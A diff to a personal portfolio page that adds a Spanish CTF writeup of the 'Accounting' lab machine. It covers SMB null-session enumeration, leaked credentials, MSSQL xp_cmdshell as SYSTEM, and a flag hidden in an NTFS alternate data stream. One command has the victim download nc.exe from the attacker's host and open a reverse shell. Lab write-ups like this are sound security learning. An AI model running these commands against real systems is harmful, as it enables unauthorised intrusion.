@@ -11,7 +11,7 @@
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 120 96'%3E%3Cpath d='M60 86 C40 70 14 54 16 32 C18 14 40 8 54 24 L60 32 L66 23 C80 8 102 14 104 32 C106 54 80 70 60 86 Z' fill='none' stroke='%237b1e2c' stroke-width='8' stroke-linejoin='round'/%3E%3C/svg%3E">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Newsreader:ital,opsz,wght@0,6..72,400;0,6..72,500;1,6..72,400&family=Nanum+Pen+Script&display=swap">
+<link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Newsreader:ital,opsz,wght@0,6..72,400;0,6..72,500;1,6..72,400&family=Nanum+Pen+Script&family=IBM+Plex+Mono:wght@400;500&display=swap">
 <style>
 *,*::before,*::after{box-sizing:border-box}
 body{margin:0}
@@ -27,6 +27,8 @@ img{max-width:100%}
   --line:#e9dfe1;
   --serif:"Newsreader", "Iowan Old Style", Georgia, serif;
   --hand:"Nanum Pen Script", "Comic Sans MS", "Bradley Hand", cursive;
+  --mono:"IBM Plex Mono", ui-monospace, "SF Mono", Menlo, Consolas, monospace;
+  --chalk:#faf6f6;
   color-scheme:light;
 }
 html,body{background:var(--paper);color:var(--ink)}
@@ -219,8 +221,10 @@ button.copy:hover{background:var(--bordo-wash)}
 .sec .a2 svg{margin-right:100px}
 .sec .a3{left:10px;top:560px;width:170px;transform:rotate(-2deg)}
 .sec .a3 svg{margin-left:80px}
-.sec .a4{right:10px;top:620px;width:180px;transform:rotate(2deg);align-items:flex-end;text-align:right}
+.sec .a4{right:10px;top:910px;width:180px;transform:rotate(2deg);align-items:flex-end;text-align:right}
 .sec .a4 svg{position:absolute;left:-58px;top:4px}
+.sec .a5{left:20px;top:640px;width:170px;transform:rotate(-3deg)}
+.sec .a5 svg{margin-left:96px}
 
 .about .a1{left:20px;top:40px;transform:rotate(-4deg);text-decoration:none;align-items:center;text-align:center}
 .heart-ann svg{width:96px;height:78px}
@@ -264,6 +268,40 @@ button.copy:hover{background:var(--bordo-wash)}
   .flow-arrow{transform:rotate(90deg)}
   .notes,.fork-row{grid-template-columns:1fr}
 }
+
+/* ---------- writeups ---------- */
+.writeup-card{display:flex;flex-direction:column;gap:8px;text-decoration:none;color:inherit;margin-top:6px;transform:rotate(.6deg)}
+.writeup-card:hover{background:var(--bordo-wash)}
+.writeup-card .kicker{font-family:var(--hand);font-size:22px;color:var(--ink-soft);line-height:1}
+.writeup-card p{font-size:16.5px}
+.writeup-card .go{font-family:var(--hand);font-size:25px;color:var(--bordo)}
+.tagline{display:flex;flex-wrap:wrap;gap:6px 10px;font-family:var(--mono);font-size:13px;color:var(--ink-soft)}
+.tagline span{border:1.5px dashed var(--line);border-radius:14px;padding:1px 10px}
+
+.wu-meta{display:flex;flex-wrap:wrap;gap:6px 22px;font-family:var(--hand);font-size:25px;color:var(--bordo);margin:6px 0 10px}
+.writeup{max-width:720px;display:flex;flex-direction:column;gap:18px;line-height:1.7;min-width:0}
+.writeup > *{margin:0}
+.writeup h2{font-size:32px;font-weight:500;line-height:1.15;margin-top:34px;position:relative;display:inline-block;align-self:flex-start;text-wrap:balance}
+.writeup h2::after{content:"";position:absolute;left:-2px;right:-8px;bottom:-8px;height:10px;
+  background:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 220 12' preserveAspectRatio='none'%3E%3Cpath d='M2 7 Q50 2 100 7 T216 5' fill='none' stroke='%237b1e2c' stroke-width='2.2' stroke-linecap='round'/%3E%3C/svg%3E") no-repeat center/100% 100%}
+.writeup ul{padding-left:1.1em;display:flex;flex-direction:column;gap:8px}
+.writeup li::marker{content:"✎  ";color:var(--bordo)}
+.writeup a{color:var(--bordo);text-underline-offset:4px}
+.writeup :not(pre) > code{font-family:var(--mono);font-size:.84em;background:var(--chalk);border:1px solid var(--line);border-radius:4px;padding:1px 5px;word-break:break-word}
+.writeup pre.code{position:relative;font-family:var(--mono);font-size:14px;line-height:1.6;background:var(--chalk);color:var(--ink);
+  border:2px solid var(--ink);padding:16px 64px 16px 18px;overflow-x:auto;max-width:100%;
+  border-radius:255px 14px 225px 12px / 12px 225px 14px 255px}
+.writeup pre.code[data-lang]::before{content:attr(data-lang);position:absolute;top:6px;right:16px;
+  font-family:var(--hand);font-size:22px;color:var(--bordo);line-height:1}
+.writeup pre.code code{font-family:inherit;white-space:pre}
+.writeup pre.ascii{font-size:11px;line-height:1.2;color:var(--bordo);border-style:dashed;border-color:var(--bordo)}
+.writeup blockquote.margin{border-left:2px solid var(--bordo);padding:2px 0 2px 16px;margin:4px 0 4px 4px;transform:rotate(-.6deg);
+  display:flex;flex-direction:column;gap:10px;color:var(--ink-soft);font-size:16.5px}
+.writeup blockquote.margin p, .writeup blockquote.margin ul{margin:0}
+.writeup blockquote.margin strong:first-child{font-family:var(--hand);font-weight:400;font-size:26px;color:var(--bordo);margin-right:4px}
+.writeup hr.scribble-rule{border:0;height:14px;margin:18px 0;
+  background:url("data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 400 14' preserveAspectRatio='none'%3E%3Cpath d='M2 8 Q100 2 200 8 T398 6' fill='none' stroke='%23e9dfe1' stroke-width='2' stroke-linecap='round'/%3E%3C/svg%3E") no-repeat center/100% 100%}
+.writeup .end{font-family:var(--hand);font-size:30px;color:var(--bordo);transform:rotate(-2deg);align-self:flex-start;margin-top:10px}
 
 /* ---------- responsive ---------- */
 @media (max-width:900px){
@@ -517,6 +555,8 @@ button.copy:hover{background:var(--bordo-wash)}
   <article class="sketch sec" aria-labelledby="thl-title">
     <p class="ann a1"><span>community-built</span><small>vulnerable machines, made to be broken</small>
       <svg viewBox="0 0 70 40" aria-hidden="true"><path d="M4 8 Q36 4 62 30"/><path d="M50 30 L63 31 L60 18"/></svg></p>
+    <p class="ann a5"><span>my notes,<br>step by step</span><small>mistakes included</small>
+      <svg viewBox="0 0 70 40" aria-hidden="true"><path d="M4 8 Q36 4 62 30"/><path d="M50 30 L63 31 L60 18"/></svg></p>
     <p class="ann a4"><svg viewBox="0 0 70 40" aria-hidden="true"><path d="M66 16 Q36 6 8 24"/><path d="M12 12 L7 25 L21 27"/></svg>
       <span>theory, too</span><small>networks, threats, incident response</small></p>
 
@@ -537,6 +577,14 @@ button.copy:hover{background:var(--bordo-wash)}
       <p>So far: <span class="circled">2 machines rooted</span>, and counting.</p>
       <div class="links"><a href="https://labs.thehackerslabs.com/hacker/10596" target="_blank" rel="noopener">my profile</a></div>
 
+      <a class="writeup-card step" href="#writeup-accounting">
+        <span class="kicker">writeup · Windows · easy</span>
+        <h3>Accounting</h3>
+        <p>SMB null session, leaked credentials, MSSQL <code>xp_cmdshell</code> running as SYSTEM. The real flag was hiding in an NTFS alternate data stream.</p>
+        <div class="tagline"><span>smb</span><span>mssql</span><span>xp_cmdshell</span><span>ADS</span></div>
+        <span class="go">read the writeup →</span>
+      </a>
+
       <div class="cert step">
         <svg class="seal" viewBox="0 0 60 60" aria-hidden="true"><circle cx="30" cy="26" r="16"/><path d="M22 40 L18 56 L26 50 L30 57 L34 50 L42 56 L38 40"/><path d="M24 26 L29 31 L37 21"/></svg>
         <div>
@@ -546,6 +594,145 @@ button.copy:hover{background:var(--bordo-wash)}
         </div>
       </div>
     </div>
+  </article>
+</main>
+
+<main class="view page" data-view="writeup-accounting" id="writeup-accounting" hidden>
+  <div class="topbar"><a class="back" href="#security">← back to security</a><span class="crumb">writeup</span></div>
+  <div class="page-head">
+    <svg viewBox="0 0 120 96" filter="url(#wobble)" aria-hidden="true"><path d="M10 14 L110 12 L112 84 L8 86 Z"/><path d="M10 28 L111 27"/><path d="M24 46 L36 54 L24 62"/><path d="M44 64 L66 63"/><circle cx="20" cy="20" r="2"/><circle cx="29" cy="20" r="2"/></svg>
+    <h1>Accounting</h1>
+  </div>
+  <div class="wu-meta"><span>✶ The Hackers Labs</span><span>Windows</span><span>easy</span><span>Dec 12, 2026</span><span>(in Spanish)</span></div>
+  <p class="lede">Máquina Windows de dificultad fácil. El camino termina siendo: enumerar SMB con sesión nula, encontrar unas credenciales filtradas en un recurso compartido, usarlas para conectarme al SQL Server y desde ahí ejecutar comandos como <code>nt authority\system</code> para tirarme una reverse shell.</p>
+  <article class="writeup" lang="es">
+<h2>Reconocimiento</h2>
+<p>Arranco mirando mis interfaces de red para saber desde dónde estoy trabajando:</p>
+<pre class="code" data-lang="bash"><code>ip a
+</code></pre>
+<p>Me aparece <code>eth0</code>, así que tiro un <code>arp-scan</code> sobre esa interfaz para descubrir hosts en el segmento:</p>
+<pre class="code" data-lang="bash"><code>sudo arp-scan -I eth0 -l
+</code></pre>
+<p>Ahí encuentro la IP de la máquina víctima: <code>192.168.56.101</code>.</p>
+<p>Confirmo que está viva con un ping:</p>
+<pre class="code" data-lang="bash"><code>ping -c1 192.168.56.101
+</code></pre>
+<p>Recibo respuesta, así que el host está activo y puedo seguir.</p>
+<h2>Enumeración de puertos</h2>
+<p>Hago un escaneo completo de todos los puertos TCP:</p>
+<pre class="code" data-lang="bash"><code>sudo nmap -p- --open --min-rate 5000 -vvv -n -Pn 192.168.56.101 -oG allPorts
+</code></pre>
+<blockquote class="margin">
+<p><strong>Nota mía:</strong> acá usé <code>--min-rate 5000</code>, pero aprendí que un <code>--min-rate 1000</code> es más prolijo/silencioso. Tirar 5000 paquetes por segundo es ruidoso y, en un entorno real con IDS/IPS, es una forma rápida de que te detecten. Para labs no pasa nada, pero me lo quiero acostumbrar a hacer bien.</p>
+</blockquote>
+<p>Para quedarme solo con los puertos abiertos y en formato separado por comas (listo para pegarlo en el próximo nmap):</p>
+<pre class="code" data-lang="bash"><code>grep -oP '\d{1,5}(?=/open)' allPorts | paste -sd, -
+</code></pre>
+<h2>Enumeración de servicios y versiones</h2>
+<p>Con los puertos ya filtrados, lanzo el escaneo de scripts por defecto + detección de versiones:</p>
+<pre class="code" data-lang="bash"><code>sudo nmap -sCV -p [puertos] -oN targeted
+</code></pre>
+<p>De acá saco dos cosas importantes:</p>
+<ul>
+<li>Un <strong>HTTP</strong> que, al entrar, me muestra un <strong>login</strong>. No tengo credenciales todavía, así que lo dejo anotado y sigo por otro lado.</li>
+<li>Un puerto que pinta ser un <strong>SQL Server (MSSQL)</strong>.</li>
+</ul>
+<h2>Enumeración SMB</h2>
+<p>Listo los recursos compartidos usando una <strong>sesión nula</strong> (<code>-N</code>, sin credenciales):</p>
+<pre class="code" data-lang="bash"><code>smbclient -N -L \\\\192.168.56.101
+</code></pre>
+<p>Me conecto al recurso <code>Compac</code>, también sin credenciales:</p>
+<pre class="code" data-lang="bash"><code>smbclient -N \\\\192.168.56.101/Compac
+</code></pre>
+<p>Navegando entro al directorio <code>Empresas</code> y encuentro un archivo <code>sql.txt</code>. Lo descargo:</p>
+<pre class="code"><code>get sql.txt
+</code></pre>
+<p>Dentro del archivo hay <strong>credenciales</strong>. 🎯</p>
+<p>Para tener más claro qué permisos tengo sobre los recursos, lo verifico con <code>netexec</code>:</p>
+<pre class="code" data-lang="bash"><code>netexec smb 192.168.56.101 -u 'guest' -p ''
+</code></pre>
+<p>Confirmo que sobre el directorio <code>Compac</code> tengo acceso de <strong>lectura y escritura</strong>.</p>
+<h2>Acceso inicial — MSSQL</h2>
+<p>Con las credenciales del <code>sql.txt</code>, me conecto al SQL Server con <code>impacket-mssqlclient</code>:</p>
+<pre class="code" data-lang="bash"><code>impacket-mssqlclient -port 49992 [user]:[password]@192.168.56.101
+</code></pre>
+<p>Me devuelve una consola SQL interactiva. Pruebo si puedo ejecutar comandos del sistema con <code>xp_cmdshell</code>:</p>
+<pre class="code" data-lang="sql"><code>EXEC xp_cmdshell 'whoami'
+</code></pre>
+<p>Y me responde <code>nt authority\system</code>. O sea que la cuenta del servicio SQL corre con los máximos privilegios del sistema, así que cualquier comando que ejecute desde acá lo hago como <code>system</code>.</p>
+<blockquote class="margin">
+<p><strong>Nota mía:</strong> si <code>xp_cmdshell</code> hubiera estado deshabilitado, habría tenido que activarlo primero con <code>sp_configure</code> (<code>EXEC sp_configure 'show advanced options', 1; RECONFIGURE; EXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;</code>). En este caso ya estaba disponible.</p>
+</blockquote>
+<h2>Shell como system</h2>
+<p>Ya que puedo ejecutar comandos como <code>system</code>, me armo una reverse shell con <code>nc.exe</code>.</p>
+<p><strong>Terminal 1 —</strong> dejo el listener a la escucha:</p>
+<pre class="code" data-lang="bash"><code>nc -nvlp 8080
+</code></pre>
+<p><strong>Terminal 2 —</strong> busco el binario de <code>nc.exe</code>, lo copio a mi directorio de trabajo y levanto un servidor HTTP para servirlo:</p>
+<pre class="code" data-lang="bash"><code>locate nc.exe
+cp /ruta/a/nc.exe .
+python3 -m http.server 80
+</code></pre>
+<p><strong>En la consola SQL —</strong> hago que la víctima descargue <code>nc.exe</code> desde mi servidor y me devuelva una shell apuntando a mi listener:</p>
+<pre class="code" data-lang="sql"><code>EXEC xp_cmdshell 'curl http://192.168.56.102/nc.exe -o C:\Users\Public\Downloads\nc.exe &amp; C:\Users\Public\Downloads\nc.exe 192.168.56.102 8080 -e C:\Windows\system32\cmd.exe'
+</code></pre>
+<blockquote class="margin">
+<p>Mi IP de atacante es <code>192.168.56.102</code>: sirvo el <code>nc.exe</code> por el puerto 80 y recibo la shell por el 8080.</p>
+</blockquote>
+<p>Vuelvo a la Terminal 1 y me llega la conexión: tengo una consola en la máquina víctima con todos los permisos (<code>nt authority\system</code>).</p>
+<hr class="scribble-rule">
+<h2>Flags</h2>
+<p>Con la shell como <code>system</code> ya puedo ir a buscar las flags. Arranco por la del usuario <code>contpaqi</code>:</p>
+<pre class="code" data-lang="cmd"><code>dir C:\Users\contpaqi\Desktop
+type C:\Users\contpaqi\Desktop\user.txt
+</code></pre>
+<p>Ahí tengo la primera. Voy por la del <code>admin</code>:</p>
+<pre class="code" data-lang="cmd"><code>dir C:\Users\admin\Desktop
+type C:\Users\admin\Desktop\root.txt
+</code></pre>
+<p>Pero acá viene la trampa: en vez de una flag normal me aparece un <strong>arte ASCII</strong>:</p>
+<pre class="code ascii"><code>                      ____...                                  
+             .-&quot;--&quot;&quot;&quot;&quot;.__    `.                                
+            |            `    |                                
+  (         `._....------.._.:          
+   )         .()''        ``().                                
+  '          () .=='  `===  `-.         
+   . )       (         g)                                
+    )         )     /        J          
+   (          |.   /      . (                                  
+   $$         (.  (_'.   , )|`                                 
+   ||         |\`-....--'/  ' \                                
+  /||.         \\ | | | /  /   \.                              
+ //||(\         \`-===-'  '     \o.                            
+.//7' |)         `. --   / (     OObaaaad888b.                 
+(&lt;&lt;. / |     .a888b`.__.'d\     OO888888888888a.               
+ \  Y' |    .8888888aaaa88POOOOOO888888888888888.              
+  \  \ |   .888888888888888888888888888888888888b              
+   |   |  .d88888P88888888888888888888888b8888888.             
+   b.--d .d88888P8888888888888888a:f888888|888888b             
+   88888b 888888|8888888888888888888888888\8888888
+</code></pre>
+<p>O sea, esto claramente <strong>no es la flag</strong> que cierra el ejercicio. Es un señuelo para despistar.</p>
+<p>Busco la flag real en otras ubicaciones y no aparece por ningún lado, así que vuelvo al <code>root.txt</code> del <code>admin</code>, que es donde debería estar sí o sí. Lo que se me ocurre probar sobre ese archivo en particular es enumerar los <strong>Flujos de Datos Alternativos (Alternate Data Streams, ADS)</strong>.</p>
+<blockquote class="margin">
+<p><strong>¿Qué son los ADS?</strong> Es una funcionalidad propia del sistema de archivos <strong>NTFS</strong> que permite guardar información extra asociada a un archivo sin tocar su contenido principal. Normalmente se usan para metadatos y datos complementarios, pero también sirven para <strong>esconder información o archivos</strong> de forma poco visible para el usuario — justo lo que pinta que pasa acá.</p>
+<p>Lo bueno es que el propio comando <code>dir</code> permite enumerarlos, así que de secretos no tienen tanto.</p>
+<p>Referencias:</p>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-fscc/e2b19412-a925-4360-b009-86e3b8a020c8">Alternate Data Streams (MS-FSCC)</a></li>
+<li><a target="_blank" rel="noopener" href="https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-fscc/c54dec26-1551-4d3a-a0ea-4fa40f848eb3">Flujos de datos en NTFS (MS-FSCC)</a></li>
+<li><a target="_blank" rel="noopener" href="https://learn.microsoft.com/es-es/windows-server/administration/windows-commands/dir">Comando <code>dir</code></a></li>
+</ul>
+</blockquote>
+<p>Uso <code>dir</code> con la opción <code>/r</code>, que es la que lista los flujos de datos alternativos, y ahí salta un ADS llamado <strong><code>HI</code></strong> asociado al archivo <code>root.txt</code>:</p>
+<pre class="code" data-lang="cmd"><code>dir /r C:\Users\admin\Desktop
+</code></pre>
+<p>Como no es un archivo en sí, tengo que acceder directamente al flujo para leer su contenido. Lo hago con <code>more</code> apuntando al stream:</p>
+<pre class="code" data-lang="cmd"><code>more &lt; C:\Users\admin\Desktop\root.txt:HI:$DATA
+</code></pre>
+<p>Y ahí sí: adentro del ADS está la <strong>flag auténtica</strong> del usuario <code>admin</code>. 🚩</p>
+<p>Máquina completada. El aprendizaje grande de esta fue el de los <strong>ADS</strong>: un archivo que parece vacío o que muestra una cosa por el contenido principal puede estar escondiendo data en un stream alternativo, y conviene siempre tirar un <code>dir /r</code> cuando algo no cierra.</p>
+    <p class="end">✶ machine rooted</p>
   </article>
 </main>
 
@@ -618,7 +805,7 @@ button.copy:hover{background:var(--bordo-wash)}
 
 <script>
 (function(){
-  var views = ["home","projects","experience","security","about","contact"];
+  var views = ["home","projects","experience","security","writeup-accounting","about","contact"];
   var toastEl = document.getElementById("toast"), t;
   function toast(msg){ toastEl.textContent = msg; toastEl.hidden = false; clearTimeout(t); t = setTimeout(function(){ toastEl.hidden = true; }, 2600); }
   function show(){
